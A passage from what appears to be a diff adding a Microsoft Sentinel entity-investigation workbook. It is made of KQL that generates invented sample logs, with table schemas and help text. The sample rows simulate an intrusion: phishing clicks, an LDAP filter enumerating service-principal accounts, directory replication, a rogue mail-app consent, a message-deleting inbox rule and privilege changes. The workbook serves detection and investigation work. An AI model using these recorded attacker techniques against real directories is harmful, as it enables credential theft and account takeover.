AttachmentCount = toint(Files), EmailClusterId = hash(strcat(From, Subject)));\nlet EmailPostDeliveryEvents = materialize(EmailEvents\n    | where NetworkMessageId startswith \"phish-\" and DeliveryAction == \"Delivered\" and hash(NetworkMessageId, 8) != 3 and RecipientEmailAddress !startswith \"omar\"\n    | project TimeGenerated = TimeGenerated + 3h + hash(NetworkMessageId, 50) * 1m, NetworkMessageId, RecipientEmailAddress, Action = \"Moved to quarantine\", ActionType = \"Phish ZAP\", ActionTrigger = \"SpecialAction\", ActionResult = \"Success\", DeliveryLocation = \"Quarantine\", ThreatTypes = \"Phish\");\nlet EmailUrlInfo = materialize(EmailEvents\n    | where UrlCount > 0\n    | extend Url = iff(NetworkMessageId startswith \"phish-\", \"https://login.example.net/verify\", strcat(\"https://www.\", SenderFromDomain, \"/\"))\n    | project TimeGenerated, NetworkMessageId, Url, UrlDomain = tostring(parse_url(Url).Host), UrlLocation = \"Body\");\nlet EmailAttachmentInfo = materialize(EmailEvents\n    | where AttachmentCount > 0\n    | project TimeGenerated, NetworkMessageId, RecipientEmailAddress, FileName = \"Remittance_88213.html\", FileType = \"html\", SHA256 = hash_sha256(\"remittance\"), ThreatTypes, ThreatNames, SenderFromAddress);\nlet UrlClickEvents = materialize(\n    datatable(Minutes:int, Alias:string, ActionType:string, Through:bool, Ip:string, Workload:string)[\n        9, \"priya.nair\", \"ClickAllowed\", false, \"198.18.201.12\", \"Email\",\n        14, \"liam.walsh\", \"ClickAllowed\", false, \"198.18.204.12\", \"Email\",\n        31, \"hana.sato\", \"ClickBlocked\", false, \"198.18.205.12\", \"Email\",\n        52, \"carla.moreau\", \"ClickBlocked\", true, \"198.18.2.12\", \"Email\",\n        75, \"grace.patel\", \"ClickBlocked\", false, \"198.18.6.16\", \"Teams\"]\n    | project TimeGenerated = T0 - 62.6h + Minutes * 1m, Url = \"https://login.example.net/verify\", ActionType, AccountUpn = strcat(Alias, \"@example.com\"), Workload, NetworkMessageId = iff(Workload == \"Email\", strcat(\"phish-\", Alias), \"\"), IPAddress = Ip, ThreatTypes = iff(ActionType == \"ClickBlocked\", \"Phish\", \"\"), IsClickedThrough = Through, AppName = \"\");\nlet IdentityLogonEvents = materialize(\n    union\n    (SamplePeople\n        | mv-expand Day = range(0, 13) to typeof(int)\n        | mv-expand Hit = range(0, 1) to typeof(int)\n        | extend Seed = hash(strcat(\"id\", Alias, Day, Hit), 1000)\n        | project TimeGenerated = startofday(T0) - Day * 1d + 8h + (Seed % 540) * 1m, AccountName = Alias, DeviceName = tolower(Laptop), Target = tostring(dynamic([\"srv-101\",\"srv-107\",\"srv-112\",\"srv-118\"])[toint(Seed % 4)]), Protocol = iff(N % 29 == 4 or Alias == \"liam.walsh\", \"Ntlm\", \"Kerberos\"), LogonType = \"Resource access\", ActionType = \"LogonSuccess\", FailureReason = \"\"),\n    (datatable(AccountName:string, DeviceName:string, Target:string, Protocol:string, LogonType:string, PerDay:int)[\n        \"svc-print\", \"print-hub\", \"dc-01\", \"Ldap\", \"LDAP cleartext\", 6,\n        \"svc-scan\", \"scan-01\", \"dc-02\", \"Ldap\", \"LDAP cleartext\", 3,\n        \"svc-sql\", \"fin-sql-02\", \"srv-107\", \"Ntlm\", \"Resource access\", 5,\n        \"svc-legacy\", \"srv-131\", \"srv-118\", \"Ntlm\", \"Credentials validation\", 12,\n        \"svc-backup\", \"bkp-01\", \"dc-01\", \"Kerberos\", \"Resource access\", 4,\n        \"svc-deploy\", \"srv-110\", \"srv-122\", \"Kerberos\", \"Resource access\", 3,\n        \"tom.reyes\", \"it-lt-007\", \"dc-01\", \"Kerberos\", \"Remote desktop\", 1]\n        | mv-expand Day = range(0, 13) to typeof(int)\n        | mv-expand Hit = range(1, 12) to typeof(int)\n        | where Hit <= PerDay\n        | project TimeGenerated = startofday(T0) - Day * 1d + 1h + Hit * 97m, AccountName, DeviceName, Target, Protocol, LogonType, ActionType = \"LogonSuccess\", FailureReason = \"\"),\n    (range N from 0 to 59 step 1\n        | project TimeGenerated = T0 - 20.2h + N * 9s, AccountName = SamplePerson(N), DeviceName = \"fin-sql-02\", Target = \"dc-01\", Protocol = \"Kerberos\", LogonType = \"Credentials validation\", ActionType = iff(N % 20 == 7, \"LogonSuccess\", \"LogonFailed\"), FailureReason = iff(N % 20 == 7, \"\", \"WrongPassword\"))\n    | where TimeGenerated < T0\n    | project TimeGenerated, ActionType, Application = \"Active Directory\", LogonType, Protocol, FailureReason, AccountName, AccountDomain = \"example.com\", AccountUpn = strcat(AccountName, \"@example.com\"), AccountDisplayName = AccountName, DeviceName, DeviceType = \"\", OSPlatform = \"\", IPAddress = \"\", DestinationDeviceName = \"dc-01\", TargetDeviceName = Target, Location = \"\", AdditionalFields = dynamic({}));\nlet IdentityQueryEvents = materialize(\n    union\n    (range N from 1 to 160 step 1\n        | project TimeGenerated = T0 - 20.7h + N * 2s, ActionType = iff(N % 3 == 0, \"SAMR query\", \"LDAP query\"), QueryType = iff(N % 3 == 0, \"QueryGroup\", \"EnumerateUsers\"), QueryTarget = case(N % 9 == 0, \"Domain Admins\", N % 9 == 3, \"Enterprise Admins\", N % 9 == 6, \"Backup Operators\", strcat(\"OU-\", N % 14)), Query = iff(N % 3 == 0, \"\", \"(&(objectCategory=person)(servicePrincipalName=*))\"), AccountName = \"maya.chen\", DeviceName = \"fin-sql-02\"),\n    (range N from 1 to 280 step 1\n        | project TimeGenerated = T0 - N * 70m, ActionType = \"LDAP query\", QueryType = \"EnumerateUsers\", QueryTarget = strcat(\"OU-\", N % 5), Query = \"(objectClass=user)\", AccountName = \"svc-monitor\", DeviceName = \"srv-103\"),\n    (range N from 1 to 40 step 1\n        | project TimeGenerated = T0 - N * 8h, ActionType = \"SAMR query\", QueryType = \"QueryUser\", QueryTarget = SamplePerson(N), Query = \"\", AccountName = \"tom.reyes\", DeviceName = \"it-lt-007\")\n    | project TimeGenerated, ActionType, QueryType, QueryTarget, Query, Protocol = iff(ActionType == \"SAMR query\", \"Samr\", \"Ldap\"), AccountName, AccountUpn = strcat(AccountName, \"@example.com\"), DeviceName, IPAddress = \"\", DestinationDeviceName = \"dc-01\");\nlet IdentityDirectoryEvents = materialize(\n    datatable(Hours:real, ActionType:string, Who:string, Target:string, Device:string, Extra:string)[\n        2.4, \"Group Membership changed\", \"tom.reyes\", \"svc-report\", \"it-lt-007\", \"{\\\"TO.GROUP\\\":\\\"Domain Admins\\\"}\",\n        19.8, \"Private Data Retrieval\", \"maya.chen\", \"\", \"fin-sql-02\", \"{}\",\n        20.1, \"Directory Services replication\", \"maya.chen\", \"\", \"fin-sql-02\", \"{}\",\n        28.0, \"Group Membership changed\", \"tom.reyes\", \"hugo.dubois\", \"it-lt-007\", \"{\\\"TO.GROUP\\\":\\\"VPN users\\\"}\",\n        50.0, \"Account Password Never Expires changed\", \"tom.reyes\", \"svc-print\", \"it-lt-007\", \"{\\\"TO Account Password Never Expires\\\":\\\"True\\\"}\",\n        73.0, \"Account Delegation changed\", \"tom.reyes\", \"srv-131\", \"it-lt-007\", \"{\\\"TO AccountDelegation\\\":\\\"Unconstrained\\\"}\",\n        96.0, \"Security Principal created\", \"tom.reyes\", \"svc-report\", \"it-lt-007\", \"{}\",\n        120.0, \"Account Supported Encryption Types changed\", \"tom.reyes\", \"svc-legacy\", \"it-lt-007\", \"{\\\"TO AccountSupportedEncryptionTypes\\\":\\\"Rc4Hmac\\\"}\",\n        170.0, \"Service creation\", \"svc-deploy\", \"\", \"srv-110\", \"{\\\"ServiceName\\\":\\\"deploy-agent\\\"}\",\n        210.0, \"Group Membership changed\", \"tom.reyes\", \"diego.luna\", \"it-lt-007\", \"{\\\"TO.GROUP\\\":\\\"Server operators\\\"}\"]\n    | project TimeGenerated = T0 - Hours * 1h, ActionType, Application = \"Active Directory\", AccountName = Who, AccountUpn = strcat(Who, \"@example.com\"), AccountDisplayName = Who, TargetAccountUpn = iff(isempty(Target), \"\", strcat(Target, \"@example.com\")), TargetAccountDisplayName = Target, TargetDeviceName = \"\", DeviceName = Device, IPAddress = \"\", DestinationDeviceName = \"dc-01\", AdditionalFields = todynamic(Extra));\nlet IdentityInfo = materialize(\n    union\n    (SamplePeople | project TimeGenerated = T0 - 1d, AccountUPN = Upn, AccountDisplayName = replace_string(Alias, \".\", \" \"), Department, JobTitle = Job, Manager = \"\", AssignedRoles = iff(Alias == \"tom.reyes\", dynamic([\"Global Administrator\"]), dynamic([])), GroupMembership = iff(Alias == \"tom.reyes\", dynamic([\"Domain Admins\",\"Server operators\"]), dynamic([])), IsAccountEnabled = true),\n    (datatable(Name:string, Groups:dynamic)[\"svc-backup\", dynamic([\"Backup Operators\"]), \"svc-deploy\", dynamic([\"Server operators\"]), \"svc-sql\", dynamic([]), \"svc-print\", dynamic([]), \"svc-legacy\", dynamic([]), \"svc-monitor\", dynamic([]), \"svc-scan\", dynamic([])]\n        | project TimeGenerated = T0 - 1d, AccountUPN = strcat(Name, \"@example.com\"), AccountDisplayName = Name, Department = \"IT\", JobTitle = \"Service account\", Manager = \"\", AssignedRoles = dynamic([]), GroupMembership = Groups, IsAccountEnabled = true));\nlet CloudAppEvents = materialize(\n    union\n    (SamplePeople\n        | mv-expand Day = range(0, 13) to typeof(int)\n        | mv-expand Hit = range(0, 3) to typeof(int)\n        | extend Seed = hash(strcat(\"app\", Alias, Day, Hit), 1000)\n        | extend App = tostring(dynamic([\"Microsoft SharePoint Online\",\"Microsoft OneDrive for Business\",\"Microsoft Teams\",\"Microsoft Exchange Online\"])[toint(Seed % 4)])\n        | project TimeGenerated = startofday(T0) - Day * 1d + 8h + (Seed % 560) * 1m, App, ActionType = case(App has \"Teams\", \"MessageSent\", App has \"Exchange\", \"MailItemsAccessed\", Seed % 3 == 0, \"FileDownloaded\", \"FileAccessed\"), Who = Alias, Ip = iff(Seed % 5 < 3, \"192.0.2.10\", Home), CountryCode = Country, ISP = \"Example Broadband\", Object = strcat(\"Plan-\", Seed, \".docx\"), OAuthAppId = \"\", Admin = false, Uncommon = \"[]\", Last = \"{}\", Raw = \"{}\", External = false),\n    (datatable(Hours:real, App:string, ActionType:string, Who:string, Ip:string, CountryCode:string, ISP:string, Object:string, OAuthAppId:string, Admin:bool, Uncommon:string, Last:string, Raw:string)[\n        178.2, \"Microsoft 365\", \"UserLoggedIn\", \"maya.chen\", \"203.0.113.77\", \"NL\", \"Example Hosting\", \"\", \"\", false, \"[\\\"ISP\\\",\\\"CountryCode\\\",\\\"UserAgent\\\"]\", \"{\\\"ISP\\\":\\\"-1\\\",\\\"CountryCode\\\":\\\"-1\\\"}\", \"{}\",\n        176.9, \"Microsoft 365\", \"Consent to application.\", \"maya.chen\", \"203.0.113.77\", \"NL\", \"Example Hosting\", \"Mail Backup Pro\", \"app-mailbackup\", false, \"[\\\"ActionType\\\",\\\"ISP\\\",\\\"CountryCode\\\"]\", \"{\\\"ActionType\\\":\\\"-1\\\",\\\"ISP\\\":\\\"2\\\"}\", \"{\\\"Scopes\\\":\\\"Mail.ReadWrite Mail.Send offline_access\\\"}\",\n        130.4, \"Microsoft Exchange Online\", \"New-InboxRule\", \"maya.chen\", \"203.0.113.77\", \"NL\", \"Example Hosting\", \".\", \"\", false, \"[\\\"ActionType\\\",\\\"ISP\\\",\\\"CountryCode\\\"]\", \"{\\\"ActionType\\\":\\\"-1\\\"}\", \"{\\\"Parameters\\\":[{\\\"Name\\\":\\\"DeleteMessage\\\",\\\"Value\\\":\\\"True\\\"}]}\",\n        46.7, \"Microsoft SharePoint Online\", \"FileDownloaded\", \"maya.chen\", \"203.0.113.77\", \"NL\", \"Example Hosting\", \"Payroll-2026.xlsx\", \"\", false, \"[\\\"ISP\\\",\\\"CountryCode\\\",\\\"ObjectName\\\"]\", \"{\\\"ISP\\\":\\\"5\\\"}\", \"{\\\"SensitivityLabel\\\":\\\"Highly Confidential\\\"}\",\n        2.2, \"Microsoft Entra ID\", \"Add member to role.\", \"tom.reyes\", \"203.0.113.77\", \"NL\", \"Example Hosting\", \"svc-report@example.com\", \"\", true, \"[\\\"ISP\\\",\\\"CountryCode\\\"]\", \"{\\\"ISP\\\":\\\"-1\\\"}\", \"{}\",\n        74.0, \"Microsoft Exchange Online\", \"New-TransportRule\", \"tom.reyes\", \"198.18.202.12\", \"GB\", \"Example Broadband\", \"Company news skips filtering\", \"\", true, \"[\\\"ActionType\\\"]\", \"{\\\"ActionType\\\":\\\"-1\\\"}\", \"{}\",\n        52.0, \"Microsoft SharePoint Online\", \"SharingPolicyChanged\", \"tom.reyes\", \"198.18.202.12\", \"GB\", \"Example Broadband\", \"Anyone links allowed on Marketing\", \"\", true, \"[\\\"ActionType\\\"]\", \"{\\\"ActionType\\\":\\\"210\\\"}\", \"{}\",\n        140.0, \"Microsoft Exchange Online\", \"Add-MailboxPermission\", \"tom.reyes\", \"198.18.202.12\", \"GB\", \"Example Broadband\", \"hana.sato\", \"\", true, \"[]\", \"{}\", \"{}\",\n        262.0, \"Microsoft Teams\", \"UserLoggedIn\", \"omar.haddad\", \"198.18.90.4\", \"ES\", \"Example Hotel Wi-Fi\", \"\", \"\", false, \"[\\\"ISP\\\",\\\"CountryCode\\\"]\", \"{\\\"ISP\\\":\\\"-1\\\",\\\"CountryCode\\\":\\\"41\\\"}\", \"{}\"]\n        | project TimeGenerated = T0 - Hours * 1h, App, ActionType, Who, Ip, CountryCode, ISP, Object, OAuthAppId, Admin, Uncommon, Last, Raw, External = false),\n    (range N from 1 to 74 step 1\n        | extend P = toint(hash(strcat(\"share\", N), 120)), Kind = toint(N % 6)\n        | project TimeGenerated = T0 - N * 4.4h, App = iff(N % 2 == 0, \"Microsoft SharePoint Online\", \"Microsoft OneDrive for Business\"), ActionType = case(Kind == 0, \"AnonymousLinkCreated\", Kind == 1, \"AnonymousLinkUsed\", Kind == 2, \"SharingInvitationCreated\", Kind == 3, \"SecureLinkCreated\", Kind == 4, \"AddedToSecureLink\", \"CompanyLinkCreated\"), Who = iff(Kind == 1, \"anonymous\", SamplePerson(P)), Ip = iff(Kind == 1, \"198.51.100.9\", strcat(\"198.18.\", P, \".12\")), CountryCode = \"GB\", ISP = \"Example Broadband\", Object = strcat(tostring(dynamic([\"Price list\",\"Tender\",\"Board pack\",\"Customer export\",\"Photos\"])[toint(N / 6 % 5)]), \" \", N / 6, iff(N % 4 == 0, \".xlsx\", \".pdf\")), OAuthAppId = \"\", Admin = false, Uncommon = \"[]\", Last = \"{}\", Raw = strcat(\"{\\\"TargetUserOrGroupType\\\":\\\"\", iff(Kind in (2, 4), \"Guest\", \"\"), \"\\\",\\\"TargetUserOrGroupName\\\":\\\"\", iff(Kind in (2, 4), strcat(\"contact\", N % 5, \"@partner.example.org\"), \"\"), \"\\\"}\"), External = Kind == 1),\n    (range N from 1 to 420 step 1\n        | extend Which = toint(iff(N % 7 == 0, 1, iff(N % 60 == 0, 2, 0)))\n        | project TimeGenerated = T0 - N * 45m, App = \"Microsoft Exchange Online\", ActionType = iff(Which == 1, \"MailItemsAccessed\", \"Send\"), Who = iff(Which == 1, \"maya.chen\", SamplePerson(N % 25)), Ip = \"192.0.2.220\", CountryCode = \"IE\", ISP = \"Example Cloud\", Object = \"\", OAuthAppId = tostring(dynamic([\"app-crm\", \"app-mailbackup\", \"app-survey\"])[Which]), Admin = false, Uncommon = \"[]\", Last = \"{}\", Raw = \"{}\", External = false\n        | where not(OAuthAppId == \"app-mailbackup\" and TimeGenerated < T0 - 176.9h)),\n    (range N from 1 to 260 step 1\n        | extend P = toint(hash(strcat(\"copilot\", N), 60))\n        | project TimeGenerated = T0 - N * 73m, App = \"Microsoft 365 Copilot\", ActionType = \"CopilotInteraction\", Who = iff(N % 26 == 3, \"maya.chen\", SamplePerson(P)), Ip = \"192.0.2.10\", CountryCode = \"GB\", ISP = \"Example Broadband\", Object = \"\", OAuthAppId = \"\", Admin = false, Uncommon = \"[]\", Last = \"{}\", Raw = strcat(\"{\\\"CopilotEventData\\\":{\\\"AppHost\\\":\\\"\", tostring(dynamic([\"Teams\",\"Word\",\"Office\",\"Outlook\"])[toint(N % 4)]), \"\\\",\\\"AccessedResources\\\":[{\\\"Name\\\":\\\"\", tostring(dynamic([\"Budget 2027.xlsx\",\"Payroll-2026.xlsx\",\"Team notes.docx\",\"Customer list.xlsx\"])[toint(N % 4)]), \"\\\",\\\"SensitivityLabelId\\\":\\\"\", tostring(dynamic([\"Confidential\",\"Highly Confidential\",\"\",\"Confidential\"])[toint(N % 4)]), \"\\\"}]}}\"), External = false)\n    | where TimeGenerated < T0\n    | project TimeGenerated, Application = App, ActionType, ActivityType = \"Basic\", AccountId = Who, AccountType = iff(Admin, \"Admin\", \"Regular\"), AccountDisplayName = Who, AccountObjectId = Who, IPAddress = Ip, City = \"\", CountryCode, ISP, UserAgent = \"\", IsAdminOperation = Admin, IsAnonymousProxy = false, IsExternalUser = External, ObjectName = Object, ObjectType = iff(Object has \".\", \"File\", \"\"), OAuthAppId, UncommonForUser = todynamic(Uncommon), LastSeenForUser = todynamic(Last), RawEventData = todynamic(Raw), ActivityObjects = dynamic([]));\nlet ThreatIntelIndicators = datatable(TimeGenerated:datetime, ObservableKey:string, ObservableValue:string, Confidence:int, IsActive:bool, SourceSystem:string)[];\nlet AzureActivity = datatable(TimeGenerated:datetime, Caller:string, CallerIpAddress:string, OperationNameValue:string, ActivityStatusValue:string, ResourceGroup:string, _ResourceId:string)[];\nlet CommonSecurityLog = datatable(TimeGenerated:datetime, DeviceProduct:string, DeviceName:string, Computer:string, SourceIP:string, DestinationIP:string, SourceUserName:string, DestinationHostName:string, DeviceAction:string, Activity:string, RequestURL:string)[];\n"
+                }
+              },
+              {
+                "criteriaContext": {
+                  "operator": "Default",
+                  "resultValType": "static",
+                  "resultVal": "let IsSample = false;\nlet T0 = now();\nlet SigninLogs = union isfuzzy=true (datatable(TimeGenerated:datetime, UserPrincipalName:string, UserDisplayName:string, UserId:string, IPAddress:string, AppDisplayName:string, ClientAppUsed:string, ResultType:string, ResultDescription:string, Location:string, LocationDetails:dynamic, DeviceDetail:dynamic, RiskLevelDuringSignIn:string, RiskState:string, RiskEventTypes_V2:string, UserType:string, ResourceDisplayName:string, AuthenticationDetails:string, ConditionalAccessPolicies:dynamic, AuthenticationRequirement:string, ConditionalAccessStatus:string, UserAgent:string, AutonomousSystemNumber:string)[]), (SigninLogs);\nlet AuditLogs = union isfuzzy=true (datatable(TimeGenerated:datetime, OperationName:string, Category:string, Result:string, InitiatedBy:dynamic, TargetResources:dynamic, AdditionalDetails:dynamic, CorrelationId:string)[]), (AuditLogs);\nlet OfficeActivity = union isfuzzy=true (datatable(TimeGenerated:datetime, UserId:string, Operation:string, OfficeWorkload:string, ClientIP:string, OfficeObjectId:string, SourceFileName:string, Parameters:string, ResultStatus:string)[]), (OfficeActivity);\nlet AzureActivity = union isfuzzy=true (datatable(TimeGenerated:datetime, Caller:string, CallerIpAddress:string, OperationNameValue:string, ActivityStatusValue:string, ActivitySubstatusValue:string, ResourceGroup:string, _ResourceId:string, CategoryValue:string, CorrelationId:string, Properties:string, Properties_d:dynamic)[]), (AzureActivity);\nlet EmailEvents = union isfuzzy=true (datatable(TimeGenerated:datetime, NetworkMessageId:string, Subject:string, SenderFromAddress:string, SenderFromDomain:string, SenderDisplayName:string, SenderMailFromDomain:string, SenderIPv4:string, RecipientEmailAddress:string, RecipientDomain:string, EmailDirection:string, DeliveryAction:string, DeliveryLocation:string, LatestDeliveryLocation:string, LatestDeliveryAction:string, ThreatTypes:string, ThreatNames:string, DetectionMethods:string, ConfidenceLevel:string, EmailAction:string, EmailActionPolicy:string, OrgLevelAction:string, OrgLevelPolicy:string, UserLevelAction:string, UserLevelPolicy:string, ExchangeTransportRule:string, Connectors:string, AuthenticationDetails:string, IsFirstContact:bool, UrlCount:int, AttachmentCount:int, EmailClusterId:long)[]), (EmailEvents);\nlet UrlClickEvents = union isfuzzy=true (datatable(TimeGenerated:datetime, Url:string, ActionType:string, AccountUpn:string, Workload:string, NetworkMessageId:string, IPAddress:string, ThreatTypes:string, IsClickedThrough:bool, AppName:string)[]), (UrlClickEvents);\nlet DeviceProcessEvents = union isfuzzy=true (datatable(TimeGenerated:datetime, DeviceId:string, DeviceName:string, FileName:string, FolderPath:string, ProcessCommandLine:string, ProcessId:long, ProcessCreationTime:datetime, AccountName:string, AccountUpn:string, SHA256:string, ProcessVersionInfoCompanyName:string, InitiatingProcessFileName:string, InitiatingProcessCommandLine:string, InitiatingProcessId:long, InitiatingProcessCreationTime:datetime, InitiatingProcessParentFileName:string, InitiatingProcessParentId:long)[]), (DeviceProcessEvents);\nlet DeviceNetworkEvents = union isfuzzy=true (datatable(TimeGenerated:datetime, DeviceId:string, DeviceName:string, ActionType:string, RemoteIP:string, RemotePort:int, RemoteUrl:string, RemoteIPType:string, LocalPort:int, Protocol:string, InitiatingProcessFileName:string, InitiatingProcessCommandLine:string, InitiatingProcessId:long, InitiatingProcessAccountName:string, InitiatingProcessAccountUpn:string, InitiatingProcessVersionInfoCompanyName:string)[]), (DeviceNetworkEvents);\nlet DeviceFileEvents = union isfuzzy=true (datatable(TimeGenerated:datetime, DeviceId:string, DeviceName:string, ActionType:string, FileName:string, FolderPath:string, SHA256:string, FileOriginUrl:string, FileSize:long, InitiatingProcessFileName:string, InitiatingProcessId:long, InitiatingProcessAccountName:string, InitiatingProcessAccountUpn:string)[]), (DeviceFileEvents);\nlet DeviceLogonEvents = union isfuzzy=true (datatable(TimeGenerated:datetime, DeviceId:string, DeviceName:string, ActionType:string, AccountName:string, AccountDomain:string, LogonType:string, IsLocalAdmin:bool, RemoteIP:string, RemoteIPType:string, RemoteDeviceName:string, FailureReason:string, Protocol:string)[]), (DeviceLogonEvents);\nlet IdentityLogonEvents = union isfuzzy=true (datatable(TimeGenerated:datetime, ActionType:string, Application:string, LogonType:string, Protocol:string, FailureReason:string, AccountName:string, AccountDomain:string, AccountUpn:string, AccountDisplayName:string, DeviceName:string, DeviceType:string, OSPlatform:string, IPAddress:string, DestinationDeviceName:string, TargetDeviceName:string, Location:string, AdditionalFields:dynamic)[]), (IdentityLogonEvents);\nlet IdentityDirectoryEvents = union isfuzzy=true (datatable(TimeGenerated:datetime, ActionType:string, Application:string, AccountName:string, AccountUpn:string, AccountDisplayName:string, TargetAccountUpn:string, TargetAccountDisplayName:string, TargetDeviceName:string, DeviceName:string, IPAddress:string, DestinationDeviceName:string, AdditionalFields:dynamic)[]), (IdentityDirectoryEvents);\nlet IdentityQueryEvents = union isfuzzy=true (datatable(TimeGenerated:datetime, ActionType:string, QueryType:string, QueryTarget:string, Query:string, Protocol:string, AccountName:string, AccountUpn:string, DeviceName:string, IPAddress:string, DestinationDeviceName:string)[]), (IdentityQueryEvents);\nlet CloudAppEvents = union isfuzzy=true (datatable(TimeGenerated:datetime, Application:string, ActionType:string, ActivityType:string, AccountId:string, AccountType:string, AccountDisplayName:string, AccountObjectId:string, IPAddress:string, City:string, CountryCode:string, ISP:string, UserAgent:string, IsAdminOperation:bool, IsAnonymousProxy:bool, IsExternalUser:bool, ObjectName:string, ObjectType:string, OAuthAppId:string, UncommonForUser:dynamic, LastSeenForUser:dynamic, RawEventData:dynamic, ActivityObjects:dynamic)[]), (CloudAppEvents);\nlet CommonSecurityLog = union isfuzzy=true (datatable(TimeGenerated:datetime, DeviceVendor:string, DeviceProduct:string, DeviceName:string, Computer:string, SourceIP:string, DestinationIP:string, SourceUserName:string, DestinationHostName:string, DeviceAction:string, Activity:string, SentBytes:long, RequestURL:string)[]), (CommonSecurityLog);\nlet SecurityIncident = union isfuzzy=true (datatable(TimeGenerated:datetime, IncidentName:string, IncidentNumber:int, Title:string, Description:string, Severity:string, Status:string, Classification:string, ClassificationReason:string, ClassificationComment:string, Owner:dynamic, ProviderName:string, FirstModifiedTime:datetime, LastModifiedTime:datetime, CreatedTime:datetime, ClosedTime:datetime, RelatedAnalyticRuleIds:dynamic, AlertIds:dynamic, Comments:dynamic, Labels:dynamic, IncidentUrl:string, AdditionalData:dynamic, ModifiedBy:string)[]), (SecurityIncident);\nlet SecurityAlert = union isfuzzy=true (datatable(TimeGenerated:datetime, StartTime:datetime, SystemAlertId:string, AlertName:string, DisplayName:string, AlertSeverity:string, Description:string, ProductName:string, ProviderName:string, Tactics:string, Techniques:string, Entities:string, ExtendedProperties:string, Status:string)[]), (SecurityAlert);\nlet ThreatIntelIndicators = union isfuzzy=true (datatable(TimeGenerated:datetime, ObservableKey:string, ObservableValue:string, Confidence:int, IsActive:bool, SourceSystem:string, Data:dynamic, ValidUntil:datetime)[]), (ThreatIntelIndicators);\nlet DeviceInfo = union isfuzzy=true (datatable(TimeGenerated:datetime, DeviceId:string, DeviceName:string, DeviceType:string, DeviceCategory:string, OSPlatform:string, OSVersionInfo:string, ClientVersion:string, OnboardingStatus:string, SensorHealthState:string, ExposureLevel:string, IsInternetFacing:bool, PublicIP:string, MachineGroup:string, LoggedOnUsers:dynamic)[]), (DeviceInfo);\nlet IdentityInfo = union isfuzzy=true (datatable(TimeGenerated:datetime, AccountUPN:string, AccountDisplayName:string, Department:string, JobTitle:string, Manager:string, AssignedRoles:dynamic, GroupMembership:dynamic, IsAccountEnabled:bool)[]), (IdentityInfo);\nlet Took = (d:timespan) { case(isnull(d), \"\", d < 1m, \"< 1 min\", d < 1h, strcat(toint(d / 1m), \" min\"), d < 1d, strcat(toint(d / 1h), \" h\", iff(d % 1h < 1m, \"\", strcat(\" \", toint((d % 1h) / 1m), \" min\"))), strcat(toint(d / 1d), \" d\", iff(d % 1d < 1h, \"\", strcat(\" \", toint((d % 1d) / 1h), \" h\")))) };\nlet Pad = (n:long) { substring(strcat(\"00\", n), strlen(strcat(\"00\", n)) - 3) };\nlet Thousands = (n:long) { case(n < 1000, tostring(n), n < 1000000, strcat(n / 1000, \",\", Pad(n % 1000)), strcat(n / 1000000, \",\", Pad(n / 1000 % 1000), \",\", Pad(n % 1000))) };\nlet Clock = (t:datetime) { format_datetime(datetime_utc_to_local(t, Zone), \"HH:mm\") };\nlet Day = (t:datetime) { strcat(dynamic([\"Sun\",\"Mon\",\"Tue\",\"Wed\",\"Thu\",\"Fri\",\"Sat\"])[toint(dayofweek(datetime_utc_to_local(t, Zone)) / 1d)], \" \", dayofmonth(datetime_utc_to_local(t, Zone)), \" \", dynamic([\"Jan\",\"Feb\",\"Mar\",\"Apr\",\"May\",\"Jun\",\"Jul\",\"Aug\",\"Sep\",\"Oct\",\"Nov\",\"Dec\"])[monthofyear(datetime_utc_to_local(t, Zone)) - 1]) };\nlet Some = (n:long, one:string, many:string) { strcat(n, \" \", iff(n == 1, one, many)) };\nlet Both = (a:string, b:string) { case(isempty(a), b, isempty(b), a, strcat(a, \". \", b)) };\nlet OwnerOf = (o:dynamic) { coalesce(tostring(o.assignedTo), tostring(o.userPrincipalName), tostring(o.email)) };\n"
+                }
+              }
+            ]
+          },
+          {
+            "id": "20d39306-8f3f-5051-861a-9130e949b620",
+            "version": "KqlParameterItem/1.0",
+            "name": "SelfBook",
+            "type": 1,
+            "isHiddenWhenLocked": true,
+            "query": "resources\n| where type =~ 'microsoft.insights/workbooks'\n| where tostring(properties.displayName) == 'Entity investigation' and tostring(properties.sourceId) =~ '{Home}'\n| project id\n| take 1",
+            "crossComponentResources": [
+              "value::all"
+            ],
+            "queryType": 1,
+            "resourceType": "microsoft.resourcegraph/resources"
+          }
+        ],
+        "style": "pills",
+        "queryType": 0,
+        "resourceType": "microsoft.operationalinsights/workspaces"
+      },
+      "name": "settings"
+    },
+    {
+      "type": 1,
+      "content": {
+        "json": "**Sample data**: all names, devices and addresses are invented. Set **Data** to **Live** to query the workspace.",
+        "style": "upsell"
+      },
+      "name": "sample banner",
+      "conditionalVisibility": {
+        "parameterName": "Data",
+        "comparison": "isEqualTo",
+        "value": "sample"
+      }
+    },
+    {
+      "type": 12,
+      "content": {
+        "version": "NotebookGroup/1.0",
+        "groupType": "editable",
+        "items": [
+          {
+            "type": 1,
+            "content": {
+              "json": "### Definitions\n- **Entity**: full or partial name. `maya.chen` matches the account, its mailbox and its device sessions.\n- **Tables**: the logs to search. Clear large tables, and tables on the Basic or data lake plan.\n- **New**: not seen for this entity in the 30 days before the time range.\n- **Relationships**: a line means both names are in the same record. Select a node to list the records.\n\nTables that do not exist in the workspace are skipped."
+            },
+            "name": "help text"
+          },
+          {
+            "type": 3,
+            "content": {
+              "version": "KqlItem/1.0",
+              "query": "let Zone = \"{TimeZone}\";\n{Source}\nunion isfuzzy=true\n    (SigninLogs | summarize Rows = count(), Newest = max(TimeGenerated) | extend Table = \"SigninLogs\", [\"Used for\"] = \"Sign-ins\", [\"How to connect\"] = \"Microsoft Entra ID connector\"),\n    (AuditLogs | summarize Rows = count(), Newest = max(TimeGenerated) | extend Table = \"AuditLogs\", [\"Used for\"] = \"Directory changes\", [\"How to connect\"] = \"Microsoft Entra ID connector\"),\n    (OfficeActivity | summarize Rows = count(), Newest = max(TimeGenerated) | extend Table = \"OfficeActivity\", [\"Used for\"] = \"Inbox rules and files\", [\"How to connect\"] = \"Microsoft 365 connector\"),\n    (SecurityAlert | summarize Rows = count(), Newest = max(TimeGenerated) | extend Table = \"SecurityAlert\", [\"Used for\"] = \"Alerts\", [\"How to connect\"] = \"Enable analytics rules or the Microsoft Defender XDR connector\"),\n    (SecurityIncident | summarize Rows = count(), Newest = max(TimeGenerated) | extend Table = \"SecurityIncident\", [\"Used for\"] = \"Incidents and classification\", [\"How to connect\"] = \"Connect Microsoft Sentinel to the workspace\"),\n    (DeviceProcessEvents | summarize Rows = count(), Newest = max(TimeGenerated) | extend Table = \"DeviceProcessEvents\", [\"Used for\"] = \"Processes\", [\"How to connect\"] = 